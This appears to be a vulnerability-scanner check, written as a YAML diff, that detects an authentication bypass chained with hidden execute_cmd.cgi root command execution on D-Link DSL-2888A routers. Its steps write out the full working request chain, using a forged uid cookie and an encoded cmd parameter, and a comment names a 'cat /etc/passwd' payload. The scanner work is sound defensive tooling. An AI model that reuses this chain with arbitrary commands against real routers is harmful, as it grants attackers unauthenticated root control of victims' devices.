@@ -1,0 +1,191 @@
+# D-Link DSL-2888A < AU_2.31_V1.1.47ae55 — authentication bypass chained with
+# the hidden execute_cmd.cgi command execution (CVE-2020-24577 .. CVE-2020-24581,
+# Trustwave TWSL2020-011).
+#
+# Ported from OpenVAS/Greenbone NVT
+# `2020/dlink/gb_dlink_dsl_devices_mult_vuln_dec20.nasl`
+# (OID 1.3.6.1.4.1.25623.1.0.117117, GPL-2.0-only). The NVT reports the five
+# CVEs of the advisory together, so this feed carries all five as well.
+#
+# The bugs:
+#   * Authentication bypass (CVE-2020-24579): the session cookie `uid` is
+#     marked authenticated without a valid password. The NASL triggers it by a
+#     plain GET of /page/login/login_succ.html with a random `uid` cookie; every
+#     later request carrying that cookie is logged in.
+#   * Hidden debug CGI (CVE-2020-24581): /cgi-bin/execute_cmd.cgi?timestamp=..&cmd=..
+#     runs `cmd` as root for any authenticated session — with the bypass above,
+#     unauthenticated RCE.
+#
+# Detection — the NASL request first, then a benign exploitation proof:
+#   1. GET /page/login/login_succ.html with a fresh random uid cookie; the reply
+#      must carry the NASL's `top.location.href = "/index.html";` redirect.
+#   2. Real RCE proof (QoD 97). With the same cookie, GET execute_cmd.cgi with
+#      cmd = `echo NOCTIS$((A+B))`, A/B random per run. Only a shell evaluates
+#      the arithmetic expansion and returns NOCTIS<A+B>; the sum never appears
+#      in the request, so a reflecting or character-stripping page cannot
+#      produce it. Nothing is written, read or persisted on the device.
+#   3. Fallback (QoD 75, the NASL's own proof): GET /index.html with the cookie
+#      and look for the NASL's authenticated-dashboard markers — covers devices
+#      where the bypass works but the hidden CGI is absent or not echoing.
+#
+# Better than the NASL:
+#   * The NASL only proves a session upgrade; this feed goes on to prove the
+#     command execution the chain grants (QoD 97 instead of 75).
+#   * The NASL runs only on hosts already fingerprinted as D-Link (CPE
+#     cpe:/o:dlink). The feed needs no fingerprint: the login_succ redirect gate
+#     plus the per-run proof identify the device, so a D-Link whose detection
+#     failed is still covered (the NVT itself notes other DSL models are hit).
+#   * The dashboard markers are read from the page into a boolean, so the
+#     device's MAC address shown on that page never ends up in the finding.
+#
+# Deviation from the Nuclei template (CVE-2020-24579.yaml): it runs
+# `cat /etc/passwd`; the echo arithmetic proof uses the same CGI without
+# reading any system file. No login POST is sent (no failed-login counter is
+# touched), exactly like the NASL.
+#
+# The CGI request goes through `tcp_connect` so `%24%28%28` / `%2B` reach the
+# device byte-for-byte (no client-side URL normalisation).
+uid: 904e4e25-c712-4de6-bf6e-a027c7bc9000
+name: "D-Link DSL-2888A Authentication Bypass and execute_cmd.cgi RCE (CVE-2020-24579, CVE-2020-24581)"
+description: |
+  D-Link DSL-2888A firmware before AU_2.31_V1.1.47ae55 authenticates any `uid`
+  session cookie that visits /page/login/login_succ.html, and exposes a hidden
+  /cgi-bin/execute_cmd.cgi that runs arbitrary commands for an authenticated
+  session (Trustwave TWSL2020-011). The feed upgrades a random cookie the way
+  the OpenVAS check does, then proves command execution with an inert
+  `echo NOCTIS$((A+B))` whose evaluated sum must come back; when the CGI does
+  not answer, the authenticated dashboard reached with the forged cookie proves
+  the authentication bypass.
+cves: [CVE-2020-24577, CVE-2020-24578, CVE-2020-24579, CVE-2020-24580, CVE-2020-24581]
+cvss: 8.8
+severity: high
+confidence_base: 0.30
+category: rce
+tags: [dlink, dsl-2888a, router, auth-bypass, command-injection, rce, iot, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2020-24579"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2020-24581"
+  - "https://www.trustwave.com/en-us/resources/blogs/spiderlabs-blog/d-link-multiple-security-vulnerabilities-leading-to-rce"
+  - "https://github.com/projectdiscovery/nuclei-templates/blob/main/http/cves/2020/CVE-2020-24579.yaml"
+
+steps:
+  # ── Pre-init everything a later condition / script reads ───────────────────
+  - id: init-succ
+    action: set_var
+    var_name: succ
+    var_value: {status: 0, body: null}
+
+  - id: init-idx
+    action: set_var
+    var_name: idx
+    var_value: {status: 0, body: null}
+
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: false
+
+  - id: init-dashboard
+    action: set_var
+    var_name: dashboard
+    var_value: false
+
+  # ── Per-run values: random 10-char uid cookie (as the NASL), timestamp,
+  #    arithmetic operands and the evaluated marker we expect back ────────────
+  - id: gen
+    action: script
+    store_as: s
+    code: |
+      let a = rand_int(100000, 999999);
+      let b = rand_int(100000, 999999);
+      #{
+        uid: rand_str(10),
+        ts: rand_int(1600000000000, 1700000000000).to_string(),
+        a: a.to_string(),
+        b: b.to_string(),
+        marker: "NOCTIS" + (a + b).to_string()
+      }
+
+  # ── 1. NASL request: upgrade the random cookie via login_succ.html ─────────
+  - id: login-succ
+    action: http_request
+    method: GET
+    path: "/page/login/login_succ.html"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 10
+    headers:
+      Cookie: "uid={{s.uid}}"
+    store_as: succ
+
+  - id: gate-check
+    action: script
+    store_as: gate
+    code: |
+      succ.status == 200 && type_of(succ.body) == "string" &&
+        stridx(succ.body, "top.location.href = \"/index.html\";") >= 0
+
+  # ── 2. RCE proof through the hidden debug CGI ──────────────────────────────
+  #   %20 = space   %24%28%28 = $((   %2B = +   %29%29 = ))
+  - id: exec
+    action: tcp_connect
+    port: "{{port}}"
+    timeout_secs: 10
+    condition: "gate == true"
+    send: "GET /cgi-bin/execute_cmd.cgi?timestamp={{s.ts}}&cmd=echo%20NOCTIS%24%28%28{{s.a}}%2B{{s.b}}%29%29 HTTP/1.0\r\nHost: {{target_host}}\r\nCookie: uid={{s.uid}}\r\nConnection: close\r\n\r\n"
+    store_as: ex
+
+  # The evaluated sum must be in the reply; a raw reflection keeps $((A+B)).
+  - id: confirm-rce
+    action: match
+    source: ex.banner
+    pattern: "NOCTIS[0-9]+"
+    condition: "gate == true && ex.connected == true && type_of(ex.banner) == \"string\" && stridx(ex.banner, s.marker) >= 0"
+    on_match:
+      finding:
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "D-Link DSL-2888A authentication bypass + execute_cmd.cgi RCE confirmed: a random uid cookie was authenticated by GET /page/login/login_succ.html, then /cgi-bin/execute_cmd.cgi evaluated cmd=echo NOCTIS$(({{s.a}}+{{s.b}})) and returned {{s.marker}}"
+      stop: true
+
+  # ── 3. Fallback, the NASL's own proof: authenticated dashboard ─────────────
+  - id: index
+    action: http_request
+    method: GET
+    path: "/index.html"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 10
+    condition: "gate == true"
+    headers:
+      Cookie: "uid={{s.uid}}"
+    store_as: idx
+
+  # Reduce the page to a boolean so the MAC address it shows stays out of the
+  # finding (a match step copies its source into the evidence).
+  - id: dashboard-check
+    action: script
+    condition: "gate == true"
+    store_as: dashboard
+    code: |
+      let b = if type_of(idx.body) == "string" { idx.body } else { "" };
+      idx.status == 200 && (
+        stridx(b, "label id=\"index_Show_MacAddress\">") >= 0 ||
+        stridx(b, "Click on the pencil icon to give the device a name to make it easy to identify") >= 0 ||
+        stridx(b, "<div class=\"goto_icon\"><img src=\"/skin/gotosettings.png\"") >= 0 ||
+        stridx(b, "A new firmware is available! Do you want to download and upgrade the firmware?") >= 0
+      )
+
+  - id: confirm-bypass
+    action: match
+    source: dashboard
+    pattern: "^true$"
+    condition: "gate == true && dashboard == true"
+    on_match:
+      finding:
+        confidence_delta: 0.50
+        qod: 75
+        evidence: "D-Link DSL-2888A authentication bypass confirmed: after GET /page/login/login_succ.html with a random uid cookie, /index.html served the authenticated dashboard to that cookie without any login (execute_cmd.cgi did not return the evaluated marker)"
